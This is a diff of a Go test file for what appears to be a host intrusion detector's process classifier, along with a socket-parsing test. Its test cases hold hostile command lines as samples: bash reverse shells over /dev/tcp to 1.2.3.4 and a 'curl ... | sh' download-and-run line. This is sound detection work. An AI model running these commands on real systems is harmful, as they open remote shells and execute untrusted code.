@@ -30,6 +30,9 @@ func TestClassify(t *testing.T) {
 		{"deleted miner", Proc{Exe: "/tmp/kinsing (deleted)", Comm: "x", User: "a"}, "miner"},
 		{"shell on a socket", Proc{Exe: "/usr/bin/dash", Comm: "sh", Cmd: "sh -i", Socket: true, User: "a"}, "reverse_shell"},
 		{"bash /dev/tcp", Proc{Exe: "/usr/bin/bash", Comm: "bash", Cmd: "bash -c bash -i >& /dev/tcp/1.2.3.4/9 0>&1", User: "a"}, "reverse_shell"},
+		{"shell over /dev/tcp by descriptor", Proc{Exe: "/usr/bin/bash", Comm: "bash", Cmd: "bash -c exec 5<>/dev/tcp/1.2.3.4/9; sh <&5 >&5", User: "a"}, "reverse_shell"},
+		{"waits for a port", Proc{Exe: "/usr/bin/bash", Comm: "bash", Cmd: "bash -c until echo > /dev/tcp/127.0.0.1/5432; do sleep 1; done", User: "a"}, ""},
+		{"asks for a port", Proc{Exe: "/usr/bin/bash", Comm: "bash", Cmd: "bash -c </dev/tcp/db/3306"}, ""},
 		{"root from tmp", Proc{Exe: "/tmp/x", UID: 0, Comm: "x"}, "temp_exec"},
 		{"service from shm", Proc{Exe: "/dev/shm/x", UID: 33, Comm: "x"}, "temp_exec"},
 		{"php downloads and runs", Proc{PPID: 10, Exe: "/usr/bin/dash", Comm: "sh", Cmd: "sh -c curl http://e/x|sh", User: "a"}, "web_shell"},
@@ -45,6 +48,22 @@ func TestClassify(t *testing.T) {
 		if k, _, _ := classify(c.p, map[int]Proc{10: fpm, 99: c.p}); k != c.kind {
 			t.Errorf("%s: got %q, want %q", c.name, k, c.kind)
 		}
+	}
+}
+
+// A service's output is a unix socket to the journal, not a connection.
+func TestNetSocket(t *testing.T) {
+	dir := t.TempDir()
+	if err := os.MkdirAll(filepath.Join(dir, "net"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	tcp := "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n" +
+		"   0: 010200C0:C350 460200C0:115C 01 00000000:00000000 00:00000000 00000000  1000        0 4242 1 0000000000000000 20 4 30 10 -1\n"
+	if err := os.WriteFile(filepath.Join(dir, "net", "tcp"), []byte(tcp), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if !netSocket(dir, "4242") || netSocket(dir, "1000") || netSocket(dir, "77") {
+		t.Error("wrong socket kind")
 	}
 }
 
